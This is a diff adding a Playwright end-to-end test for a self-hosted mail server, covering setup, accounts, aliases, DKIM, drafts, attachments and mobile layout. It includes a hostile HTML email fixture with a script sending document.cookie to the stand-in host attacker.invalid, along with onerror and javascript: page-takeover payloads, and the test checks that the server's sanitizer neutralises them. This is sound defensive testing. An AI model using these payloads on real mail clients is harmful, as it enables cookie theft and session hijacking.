@@ -1,0 +1,227 @@
+import assert from 'node:assert/strict';
+import fs from 'node:fs/promises';
+import path from 'node:path';
+import { chromium, expect } from '@playwright/test';
+
+let input = '';
+for await (const chunk of process.stdin) input += chunk;
+const fixture = JSON.parse(input);
+const port = Number(process.argv[2]);
+assert(Number.isInteger(port) && port > 1024 && port <= 65535);
+const base = `https://127.0.0.1:${port}`;
+const artifacts = process.env.SOLIDMAILER_BROWSER_ARTIFACTS || path.resolve('test-results');
+await fs.mkdir(artifacts, { recursive: true, mode: 0o700 });
+const browser = await chromium.launch({ args: ['--disable-dev-shm-usage'] });
+const context = await browser.newContext({
+  ignoreHTTPSErrors: true,
+  viewport: { width: 1440, height: 1000 },
+  acceptDownloads: true,
+});
+const page = await context.newPage();
+const errors = [];
+const external = [];
+page.on('pageerror', (error) => errors.push(error.message));
+await page.route('**/*', (route) => {
+  if (
+    !route
+      .request()
+      .url()
+      .startsWith(base + '/')
+  ) {
+    external.push(route.request().url());
+    return route.abort();
+  }
+  return route.continue();
+});
+try {
+  await page.goto(base);
+  await expect(page.getByRole('heading', { name: 'Make it your mail server.' })).toBeVisible();
+  await page.getByLabel(/^Setup token/).fill(fixture.token);
+  await page.getByLabel(/^Server hostname/).fill('mail.example.test');
+  await page.getByLabel('Mail domain', { exact: true }).fill('example.test');
+  await page.getByRole('button', { name: 'Continue', exact: true }).click();
+  await page.getByLabel('Administrator name', { exact: true }).fill('Browser Administrator');
+  await page.getByLabel('Administrator email', { exact: true }).fill('admin@example.test');
+  await page.getByLabel(/^Password/).fill(fixture.adminPassword);
+  await page.getByLabel('Confirm password', { exact: true }).fill(fixture.adminPassword);
+  await page.getByRole('button', { name: 'Continue', exact: true }).click();
+  await page.getByLabel('TLS certificates', { exact: true }).selectOption('manual');
+  await page.getByLabel('Certificate contact email', { exact: true }).fill('admin@example.test');
+  await page.getByRole('button', { name: 'Create my server', exact: true }).click();
+  await expect(page.getByRole('heading', { name: 'Inbox', exact: true })).toBeVisible({
+    timeout: 30000,
+  });
+  await expect(page.getByText('mail.example.test', { exact: true })).toBeVisible();
+  const cookies = await context.cookies();
+  assert(
+    cookies.some((cookie) => cookie.httpOnly && cookie.secure && cookie.sameSite === 'Strict'),
+  );
+  assert.equal(await page.evaluate(() => document.cookie), '');
+  await page.getByRole('link', { name: 'Admin', exact: true }).click();
+  await page.getByRole('link', { name: 'Accounts', exact: true }).click();
+  await page.getByRole('button', { name: 'Create account', exact: true }).click();
+  const account = page.getByRole('dialog', { name: 'Create account', exact: true });
+  await account.getByLabel('Email address', { exact: true }).fill('bob@example.test');
+  await account.getByLabel('Display name', { exact: true }).fill('Bob Browser');
+  await account.getByLabel(/^Initial password/).fill(fixture.userPassword);
+  await account.getByRole('button', { name: 'Save', exact: true }).click();
+  await expect(account).not.toBeVisible({ timeout: 30000 });
+  await expect(page.getByText('bob@example.test', { exact: true })).toBeVisible();
+  await page.getByRole('link', { name: 'Aliases', exact: true }).click();
+  await page.getByRole('button', { name: 'Add alias', exact: true }).click();
+  const alias = page.getByRole('dialog', { name: 'Add alias', exact: true });
+  await alias.getByLabel('Alias address', { exact: true }).fill('team@example.test');
+  await alias.getByLabel('Deliver to', { exact: true }).selectOption({ label: 'bob@example.test' });
+  await alias.getByRole('button', { name: 'Save', exact: true }).click();
+  await expect(alias).not.toBeVisible();
+  await expect(page.getByText('team@example.test', { exact: true })).toBeVisible();
+  await page.getByRole('link', { name: 'Domains', exact: true }).click();
+  await page.getByRole('button', { name: 'View DNS records' }).click();
+  const records = page.getByRole('dialog', { name: 'DNS for example.test', exact: true });
+  await expect(records.getByText('sm1._domainkey.example.test', { exact: true })).toBeVisible();
+  await expect(records.locator('pre').filter({ hasText: 'v=DKIM1; k=rsa; p=' })).toBeVisible();
+  await records.getByRole('button', { name: 'Close dialog', exact: true }).click();
+  await page.getByRole('link', { name: 'Mail', exact: true }).click();
+  await page.getByRole('button', { name: 'New message', exact: true }).click();
+  let compose = page.getByRole('dialog', { name: 'New message', exact: true });
+  await compose.getByLabel('To', { exact: true }).fill('team@example.test');
+  await compose.getByLabel('Subject', { exact: true }).fill('Hello from the browser');
+  await compose.getByLabel('Message', { exact: true }).fill('A real message with an attachment.');
+  await compose.locator('input[type=file]').setInputFiles({
+    name: 'tiny.bin',
+    mimeType: 'application/octet-stream',
+    buffer: Buffer.from([0, 1, 2, 255]),
+  });
+  await expect(compose.getByText('tiny.bin', { exact: true })).toBeVisible();
+  await compose.getByRole('button', { name: 'Save draft', exact: true }).click();
+  await expect(compose).not.toBeVisible();
+  await page
+    .getByRole('navigation', { name: 'Mail folders', exact: true })
+    .getByRole('button', { name: /^Drafts/ })
+    .click();
+  await page.getByRole('button', { name: /Hello from the browser/ }).click();
+  await page.getByRole('button', { name: 'Edit draft', exact: true }).click();
+  compose = page.getByRole('dialog', { name: 'New message', exact: true });
+  await expect(compose.getByLabel('Message', { exact: true })).toHaveValue(
+    'A real message with an attachment.',
+  );
+  await compose.getByRole('button', { name: 'Send message', exact: true }).click();
+  await expect(compose).not.toBeVisible({ timeout: 30000 });
+  await expect(
+    page.getByRole('status').filter({ hasText: 'Message submitted for delivery.' }),
+  ).toBeVisible();
+  await page.getByRole('button', { name: 'Sign out', exact: true }).click();
+  await expect(page.getByRole('heading', { name: 'Welcome back.', exact: true })).toBeVisible();
+  await page.getByLabel('Email address', { exact: true }).fill('bob@example.test');
+  await page.getByLabel('Password', { exact: true }).fill(fixture.userPassword);
+  await page.getByRole('button', { name: 'Sign in', exact: true }).click();
+  await page.getByRole('button', { name: /Hello from the browser/ }).click();
+  await expect(
+    page.getByRole('heading', { name: 'Hello from the browser', exact: true }),
+  ).toBeVisible();
+  await expect(
+    page.getByText('A real message with an attachment.', { exact: true }).last(),
+  ).toBeVisible();
+  await expect(page.getByRole('link', { name: 'Admin', exact: true })).toHaveCount(0);
+  assert.equal(await page.evaluate(async () => (await fetch('/api/admin/users')).status), 403);
+  const downloadEvent = page.waitForEvent('download');
+  await page.getByRole('link', { name: /tiny.bin/ }).click();
+  const downloaded = await downloadEvent;
+  const downloadedPath = path.join(artifacts, 'tiny.bin');
+  await downloaded.saveAs(downloadedPath);
+  assert.deepEqual(await fs.readFile(downloadedPath), Buffer.from([0, 1, 2, 255]));
+  assert.equal(external.length, 0, 'Unexpected external network request');
+  const raw =
+    'From: Attacker <attacker@remote.example>\r\nTo: bob@example.test\r\nSubject: An untrusted HTML message\r\nMIME-Version: 1.0\r\nContent-Type: text/html; charset=utf-8\r\n\r\n' +
+    '<meta http-equiv="refresh" content="0;url=https://attacker.invalid/redirect">' +
+    '<style>@import url("https://attacker.invalid/style"); body{background-image:url("https://tracking.invalid/background")}</style>' +
+    '<h2>A message, safely contained.</h2><p>The readable content should survive.</p>' +
+    '<script>fetch("https://attacker.invalid/script?cookie="+document.cookie)</script>' +
+    '<img alt="Tracking image" src="https://tracking.invalid/pixel" onerror="parent.document.body.innerHTML=\'owned\'">' +
+    '<a href="javascript:parent.document.body.innerHTML=\'owned\'">Unsafe link</a>' +
+    '<iframe src="https://attacker.invalid/frame"></iframe>' +
+    '<form action="https://attacker.invalid/form"><input value="secret"><button>Submit</button></form>\r\n';
+  await page.evaluate(async (raw) => {
+    const owner = (await (await fetch('/api/me')).json()).id;
+    const request = async (name, args) => {
+      const response = await (
+        await fetch('/jmap', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            using: ['urn:ietf:params:jmap:core', 'urn:ietf:params:jmap:mail'],
+            methodCalls: [[name, { accountId: owner, ...args }, 'seed']],
+          }),
+        })
+      ).json();
+      if (response.methodResponses[0][0] !== name)
+        throw new Error('Unable to prepare browser fixture');
+      return response.methodResponses[0][1];
+    };
+    const boxes = await request('Mailbox/get', {});
+    const inbox = boxes.list.find((folder) => folder.role === 'inbox').id;
+    const blob = await (
+      await fetch(`/jmap/upload/${owner}`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'message/rfc822' },
+        body: raw,
+      })
+    ).json();
+    const result = await request('Email/import', {
+      emails: { hostile: { blobId: blob.blobId, mailboxIds: { [inbox]: true } } },
+    });
+    if (!result.created?.hostile) throw new Error('Unable to import browser fixture');
+  }, raw);
+  await page.getByRole('button', { name: /An untrusted HTML message/ }).click();
+  const frame = page.frameLocator('iframe[title="Message content"]');
+  await expect(
+    frame.getByRole('heading', { name: 'A message, safely contained.', exact: true }),
+  ).toBeVisible();
+  await expect(frame.locator('script,form,input,button,iframe,object,embed')).toHaveCount(0);
+  await expect(frame.getByText('Unsafe link', { exact: true })).not.toHaveAttribute('href');
+  await expect(frame.getByAltText('Tracking image', { exact: true })).not.toHaveAttribute('src');
+  assert.equal(
+    await frame.locator('body').evaluate(() => {
+      try {
+        void parent.document.body;
+        return false;
+      } catch {
+        return true;
+      }
+    }),
+    true,
+  );
+  assert.equal(external.length, 0, 'Tracking content escaped the default message policy');
+  await page.screenshot({ path: path.join(artifacts, 'mail-desktop.png'), fullPage: true });
+  await page.getByRole('button', { name: 'Load external images', exact: true }).click();
+  await expect
+    .poll(() => external.some((url) => url === 'https://tracking.invalid/pixel'))
+    .toBe(true);
+  assert.equal(
+    external.some((url) => /attacker\.invalid\/(script|redirect|frame|form)/.test(url)),
+    false,
+  );
+  await page.getByRole('button', { name: 'Block images', exact: true }).click();
+  await page.setViewportSize({ width: 390, height: 844 });
+  await page.screenshot({ path: path.join(artifacts, 'mail-mobile.png'), fullPage: true });
+  assert.equal(
+    await page.evaluate(
+      () => document.documentElement.scrollWidth <= document.documentElement.clientWidth,
+    ),
+    true,
+  );
+  await page.getByRole('button', { name: 'Back to messages', exact: true }).click();
+  await expect(page.getByRole('heading', { name: 'Inbox', exact: true })).toBeVisible();
+  assert.equal(errors.length, 0, errors.join('\n'));
+  console.log(
+    'Browser setup, administration, draft, delivery, attachment, isolation, hostile HTML, tracking and mobile checks passed.',
+  );
+} catch (error) {
+  await page
+    .screenshot({ path: path.join(artifacts, 'failure.png'), fullPage: true })
+    .catch(() => undefined);
+  throw error;
+} finally {
+  await context.close();
+  await browser.close();
+}
